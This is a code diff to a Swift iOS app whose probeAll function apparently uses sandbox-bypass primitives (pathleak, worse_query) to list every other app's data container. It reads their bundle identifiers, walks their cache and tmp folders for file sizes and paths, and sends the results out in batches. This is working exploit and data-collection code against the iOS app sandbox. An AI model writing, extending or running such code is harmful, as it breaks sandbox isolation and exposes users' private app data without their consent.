@@ -204,36 +204,50 @@ struct ContentView: View {
     func probeAll() {
         let g = groupID()
         log("group: \(g)")
-        var out: [[String: Any]] = []
-
-        // 1) 逐个 group 试父目录
-        let groups = ["group.b24f70af26b12cfb.1","group.b24f70af26b12cfb.2","group.b24f70af26b12cfb.3","group.b24f70af26b12cfb.4","group.b24f70af26b12cfb.5"]
-        for gg in groups {
-            for alt in [false, true] {
-                let h = worse_query("/private/var/mobile/Containers/Data/Application", gg, alt, false)
-                log("parent \(gg.suffix(1)) alt=\(alt) -> \(h)")
-                out.append(["kind": "parent", "group": gg, "alt": alt, "handle": h, "detail": errText()])
-                if h > 0 { worse_query_release(h) }
+        let base = "/private/var/mobile/Containers/Data/Application"
+        let paths = (pathleak(base, 300000) as? [String]) ?? []
+        log("containers: \(paths.count)")
+        let fm = FileManager.default
+        var rows: [[String: Any]] = []
+        var batch: [[String: Any]] = []
+        var idx = 0
+        for p in paths {
+            idx += 1
+            let h = worse_query(p, g, false, false)
+            guard h > 0 else { continue }
+            var bid = ""
+            let meta = p + "/.com.apple.mobile_container_manager.metadata.plist"
+            if let md = NSDictionary(contentsOfFile: meta) as? [String: Any] {
+                bid = (md["MCMMetadataIdentifier"] as? String) ?? ""
+            }
+            var newest: Double = 0; var size: Int64 = 0; var newestPath = ""
+            for sub in ["Library/Caches", "tmp"] {
+                let subbase = p + "/" + sub
+                guard let en = fm.enumerator(atPath: subbase) else { continue }
+                var n = 0
+                for case let rel as String in en {
+                    n += 1
+                    if n > 1500 { break }
+                    let fp = subbase + "/" + rel
+                    guard let a = try? fm.attributesOfItem(atPath: fp) else { continue }
+                    if let sz = a[.size] as? NSNumber { size += sz.int64Value }
+                    if let mt = a[.modificationDate] as? Date, mt.timeIntervalSince1970 > newest {
+                        newest = mt.timeIntervalSince1970; newestPath = fp
+                    }
+                }
+            }
+            worse_query_release(h)
+            if bid.isEmpty { continue }
+            let row: [String: Any] = ["bid": bid, "mtime": newest, "size": size, "newest": newestPath, "uuid": (p as NSString).lastPathComponent]
+            rows.append(row); batch.append(row)
+            if batch.count >= 20 {
+                send(["stage": "batch", "from": rows.count - batch.count, "total": paths.count, "rows": batch])
+                batch = []
             }
         }
-
-        // 2) pathleak 扫 UUID
-        let base = "/private/var/mobile/Containers/Data/Application"
-        let found = pathleak(base, 300000) as? [String] ?? []
-        log("pathleak -> \(found.count) paths")
-        for p in found.prefix(8) { log("  \(p)") }
-        out.append(["kind": "pathleak", "count": found.count, "sample": Array(found.prefix(30))])
-
-        // 3) 对每个找到的 UUID 申请扩展
-        var ok = 0
-        for p in found.prefix(6) {
-            let h = worse_query(p, g, false, false)
-            log("consume \(p.suffix(20)) -> \(h)")
-            out.append(["kind": "consume", "path": p, "handle": h, "detail": errText()])
-            if h > 0 { worse_query_release(h); ok += 1 }
-        }
-        log("consume ok: \(ok)")
-        send(["stage": "probe2", "group": g, "results": out])
+        if !batch.isEmpty { send(["stage": "batch", "from": rows.count - batch.count, "total": paths.count, "rows": batch]) }
+        log("done: \(rows.count) apps")
+        send(["stage": "done", "total": rows.count, "group": g])
     }
 
     func indexApps() {
